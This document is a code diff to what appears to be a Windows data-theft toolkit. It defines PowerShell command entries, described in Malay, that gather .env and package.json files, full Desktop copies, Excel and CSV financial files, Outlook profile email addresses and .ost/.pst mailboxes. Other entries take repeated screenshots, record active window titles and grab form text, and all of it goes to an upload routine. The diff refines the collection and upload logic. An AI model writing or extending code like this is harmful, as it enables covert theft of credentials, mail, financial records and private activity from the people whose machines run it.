@@ -375,27 +375,45 @@ add(C, "screenshot_loop", "10 screenshot setiap 5 saat", ps(
     "UD $f 'screenshot-loop';"
     "$bmp.Dispose();$g.Dispose();Start-Sleep 5}"))
 
-add(C, "code_repos", "Projek dalaman: git repo, node_modules skip, .env", ps(
-    UD+"$z=$env:TEMP+'\\cd.zip';Get-ChildItem $env:USERPROFILE -Recurse -Depth 3 -Force -EA 0 "
-    "|Where {$_.Name -in @('.env','package.json','docker-compose.yml') -and $_.Length -lt 1MB}|"
-    "Select -First 200|Compress-Archive -Dest $z -Force;"
-    "if(Test-Path $z){UD $z 'code-repos'}"))
+add(C, "code_repos", "Fail konfig projek (.env/package.json) + manifest senarai", ps(
+    UD+"$o=$env:TEMP+'\\cd';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    "$m=@();"
+    "Get-ChildItem $env:USERPROFILE -Recurse -Depth 2 -Force -File -EA 0|"
+    "Where {$_.Name -in @('.env','package.json','docker-compose.yml') -and $_.Length -lt 1MB}|"
+    "Select-Object -First 120|ForEach-Object{"
+    "$m+=$_.FullName;Copy-Item $_.FullName ($o+'\\'+$_.Name+'_'+[guid]::NewGuid().ToString().Substring(0,4)) -Force -EA 0};"
+    "if($m.Count -gt 0){"
+    "$m|Out-File ($o+'\\manifest.txt') -Encoding utf8;"
+    "Compress-Archive -Path ($o+'\\*') -DestinationPath ($env:TEMP+'\\cd.zip') -Force;"
+    "UD ($env:TEMP+'\\cd.zip') 'code-repos'}"
+    "else{'Tiada fail konfig'|Out-File ($o+'\\_none.txt');UD ($o+'\\_none.txt') 'code-repos-none'}"))
 
 add(C, "minus_desktop_mirror", "Salinan penuh Desktop (semua fail, tanpa tapisan)", ps(
     UD+"$z=$env:TEMP+'\\dsk.zip';Get-ChildItem \"$env:USERPROFILE\\Desktop\" -Recurse -Force -EA 0|"
     "Where Length -lt 30MB|Compress-Archive -Dest $z -Force;"
     "if(Test-Path $z){UD $z 'desktop-mirror'}"))
 
-add(C, "excel_financial", "Buku kerja Excel/CSV sahaja (audit kewangan)", ps(
-    UD+"$z=$env:TEMP+'\\x.zip';Get-ChildItem $env:USERPROFILE -Recurse -Depth 4 -Force -Include *.xls*,*.csv -EA 0|"
-    "Where {$_.Length -lt 10MB -and $_.Name -notlike '~$*'}|Select -First 300|Compress-Archive -Dest $z -Force;"
-    "if(Test-Path $z){UD $z 'excel-financial'}"))
+add(C, "excel_financial", "Spreadsheet/CSV + manifest senarai fail", ps(
+    UD+"$o=$env:TEMP+'\\xf';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    "$m=@();"
+    "foreach($d in 'Desktop','Documents','Downloads'){"
+    "$b=Join-Path $env:USERPROFILE $d;if(!(Test-Path $b)){continue};"
+    "Get-ChildItem $b -Force -File -EA 0|Where Name -match '\\.(xlsx|xls|csv)$'|"
+    "Where {$_.Length -lt 10MB -and $_.Name -notlike '~$*'}|"
+    "Select-Object -First 60|ForEach-Object{"
+    "$m+=$_.FullName;Copy-Item $_.FullName ($o+'\\'+$_.Name+'_'+[guid]::NewGuid().ToString().Substring(0,4)) -Force -EA 0}};"
+    "if($m.Count -gt 0){"
+    "$m|Out-File ($o+'\\manifest.txt') -Encoding utf8;"
+    "Compress-Archive -Path ($o+'\\*') -DestinationPath ($env:TEMP+'\\xf.zip') -Force;"
+    "UD ($env:TEMP+'\\xf.zip') 'excel-financial'}"
+    "else{'Tiada spreadsheet'|Out-File ($o+'\\_none.txt');UD ($o+'\\_none.txt') 'excel-financial-none'}"))
 
 add(C, "email_export", "Dump profil Outlook + OST/PST path (admin)", ps(
     UD+"$o=$env:TEMP+'\\em.txt';Get-ChildItem \"$env:LOCALAPPDATA\\Microsoft\\Outlook\" -EA 0|"
     "Select Name,Length,LastWriteTime|Out-File $o -Encoding utf8;"
     "Get-ItemProperty 'HKCU:\\Software\\Microsoft\\Office\\*\\Outlook\\Profiles\\*' -EA 0|"
-    "Select *|Out-File $o -Append -Encoding utf8;"
+    "Select PSChildName,EMail,DisplayName,HomeServer|"
+    "Format-List|Out-String|Out-File $o -Append -Encoding utf8;"
     "UD $o 'outlook-export'"))
 
 add(C, "outlook_pst_copy", "Salin fail .ost/.pst (mail penuh)", ps(
@@ -969,7 +987,7 @@ add(C, "screenshot_on_click", "Screenshot setiap kali klik (30 tangkapan)",
 
 add(C, "active_window_list", "Senarai tetingkap aktif sekarang (konteks)",
     ps(UD+"(Get-Process|Where MainWindowTitle|Select ProcessName,MainWindowTitle|"
-       "Out-File $env:TEMP\\w.txt -Encoding utf8);"
+       "Format-List|Out-String|Out-File $env:TEMP\\w.txt -Encoding utf8);"
        "UD ($env:TEMP+'\\w.txt') 'active-windows'"))
 
 add(C, "form_autofill_grab", "Tangkap teks borang terbuka (UIAutomation)",
